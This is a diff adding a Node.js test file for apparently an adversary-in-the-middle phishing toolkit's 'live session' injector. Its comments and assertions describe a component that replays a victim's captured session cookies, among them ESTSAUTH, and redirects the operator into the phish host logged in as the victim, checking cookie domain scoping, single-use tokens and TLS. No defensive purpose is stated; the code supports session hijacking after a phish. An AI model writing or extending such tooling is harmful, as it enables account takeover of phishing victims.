@@ -1,0 +1,63 @@
+'use strict';
+
+// The "open live session" injector: a one-shot endpoint that plants the captured
+// jar and 302s into the phish host so the operator lands logged in as the victim.
+// It must (a) carry the https port, (b) serve from the base domain so a
+// `Domain=<base>` cookie is accepted, and (c) emit host-only cookies without a
+// Domain attribute.
+
+const test = require('node:test');
+const assert = require('node:assert');
+const http = require('node:http');
+
+const { LiveSessionStore } = require('../src/main/export');
+
+function get(url) {
+  return new Promise((resolve, reject) => {
+    http.get(url, (res) => {
+      res.resume();
+      resolve({ status: res.statusCode, location: res.headers.location, setCookie: [].concat(res.headers['set-cookie'] || []) });
+    }).on('error', reject);
+  });
+}
+
+test('live session plants every cookie and redirects exactly once', async () => {
+  const store = new LiveSessionStore();
+  await store.start();
+  const token = store.register({
+    cookies: [
+      { name: 'ESTSAUTH', value: 'v', domain: 'aitm.test', path: '/', secure: true },
+      { name: 'fpc', value: 'w', path: '/', secure: true, phishHost: 'login.aitm.test' }
+    ],
+    targetUrl: 'https://login.aitm.test:8443/'
+  });
+
+  const url = store.url(token);
+  assert.ok(url.startsWith('http://'), 'loopback fallback stays plain http');
+
+  const res = await get(url);
+  assert.strictEqual(res.status, 302);
+  assert.strictEqual(res.location, 'https://login.aitm.test:8443/', 'the target keeps the phish port');
+  assert.ok(res.setCookie.some((c) => c.startsWith('ESTSAUTH=v') && /Domain=aitm\.test/i.test(c)), 'domain cookie is scoped to the base');
+  assert.ok(res.setCookie.some((c) => c.startsWith('fpc=w') && !/Domain=/i.test(c)), 'host-only cookie carries no Domain');
+
+  const again = await get(url);
+  assert.strictEqual(again.status, 410, 'the token is single-use');
+  await store.stop();
+});
+
+test('an expired token answers 410', async () => {
+  let now = 1000;
+  const store = new LiveSessionStore({ ttlMs: 100, clock: () => now });
+  await store.start();
+  const token = store.register({ cookies: [], targetUrl: 'https://login.aitm.test/' });
+  now += 5000;
+  const res = await get(store.url(token));
+  assert.strictEqual(res.status, 410);
+  await store.stop();
+});
+
+test('a tls option makes the endpoint https (Secure cookies need it)', () => {
+  const store = new LiveSessionStore({ tls: { key: 'k', cert: 'c' }, host: 'aitm.test' });
+  assert.ok(store.url('t').startsWith('https://aitm.test:'));
+});
